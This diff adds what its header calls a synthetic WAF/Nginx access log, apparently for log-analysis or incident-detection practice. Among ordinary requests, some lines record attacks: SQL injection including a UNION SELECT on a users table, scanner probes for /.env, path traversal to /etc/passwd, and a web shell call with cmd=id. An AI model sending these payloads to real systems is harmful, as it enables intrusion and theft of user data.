@@ -1,0 +1,13 @@
+# 합성 WAF/Nginx 액세스 로그 (2026-11-18 주간 근무 · 10.20.0.5 역방향 프록시 경유)
+10.20.0.5 - - [18/Nov/2026:10:02:11 +0900] "GET /board/view?id=101 HTTP/1.1" 200 1420 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" xff="10.21.4.28" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:10:08:44 +0900] "GET /board/view?id=104 HTTP/1.1" 200 1485 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" xff="10.21.3.15" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:10:15:09 +0900] "GET /board/view?id=109 HTTP/1.1" 200 1390 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" xff="10.21.8.13" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:11:12:30 +0900] "GET /help/search?q=sql+union+select+guide HTTP/1.1" 200 1510 "https://portal.lab/help" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" xff="10.21.5.31" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:11:40:02 +0900] "GET /login?user=admin%27%20OR%201%3D1-- HTTP/1.1" 403 312 "-" "sqlmap/1.8.4#stable" xff="198.51.100.77" waf="BLOCK"
+10.20.0.5 - - [18/Nov/2026:11:40:09 +0900] "GET /.env HTTP/1.1" 404 198 "-" "Nikto/2.5.0" xff="198.51.100.77" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:13:22:18 +0900] "GET /api/products?id=1 HTTP/1.1" 200 1620 "-" "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_5)" xff="10.21.4.11" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:16:41:05 +0900] "GET /board/view?id=12%2527%20OR%201%3D1-- HTTP/1.1" 403 312 "-" "curl/8.7.1" xff="203.0.113.94" waf="BLOCK"
+10.20.0.5 - - [18/Nov/2026:16:43:29 +0900] "GET /board/view?id=12%20UNION/**/SELECT%201,user_id,email,role%20FROM%20users-- HTTP/1.1" 200 28450 "-" "curl/8.7.1" xff="203.0.113.94" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:16:46:12 +0900] "GET /download?file=..%252f..%252f..%252fetc%252fpasswd HTTP/1.1" 200 2184 "-" "curl/8.7.1" xff="203.0.113.94" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:16:51:40 +0900] "POST /uploads/img_thumb.jsp?cmd=id HTTP/1.1" 200 148 "-" "curl/8.7.1" xff="203.0.113.94" waf="ALLOW"
+10.20.0.5 - - [18/Nov/2026:17:05:19 +0900] "GET /download?file=guide_2026.pdf HTTP/1.1" 200 1540 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64)" xff="10.21.4.28" waf="ALLOW"
